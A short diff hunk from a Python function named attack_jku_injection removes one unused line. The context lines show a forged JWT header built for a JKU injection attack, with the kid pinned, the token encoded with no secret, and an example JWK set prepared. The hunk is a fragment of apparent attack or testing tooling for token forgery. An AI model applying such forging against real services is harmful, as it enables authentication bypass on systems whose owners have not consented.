@@ -214,7 +214,6 @@ def attack_jku_injection(token: str, attacker_url: str) -> dict:
     # Keep kid consistent with the JWK Set we'll provide
     h["kid"] = kid
     # Sign with empty secret to demonstrate bypass (replace with real attacker key for full exploit)
-    h_no_jku = {k: v for k, v in h.items() if k != "jku"}
     forged_unsigned = encode_jwt(h, payload, secret=None)
     example_jwks = _make_example_jwk_set(kid=kid)
 
